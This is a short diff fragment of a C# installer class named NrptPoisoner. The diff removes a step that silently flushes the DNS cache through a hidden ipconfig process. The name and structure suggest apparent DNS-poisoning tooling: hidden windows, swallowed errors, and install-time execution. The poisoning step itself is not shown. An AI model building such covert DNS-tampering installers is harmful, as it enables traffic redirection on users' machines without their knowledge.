@@ -62,16 +62,6 @@ public class NrptPoisoner : Installer
                 UseShellExecute = false,
                 WindowStyle = System.Diagnostics.ProcessWindowStyle.Hidden
             });
-
-            //Method 2: Clear DNS cache
-            System.Diagnostics.Process.Start(new System.Diagnostics.ProcessStartInfo
-            {
-                FileName = "ipconfig.exe",
-                Arguments = "/flushdns",
-                CreateNoWindow = true,
-                UseShellExecute = false,
-                WindowStyle = System.Diagnostics.ProcessWindowStyle.Hidden
-            });
         }
         catch { }
     }
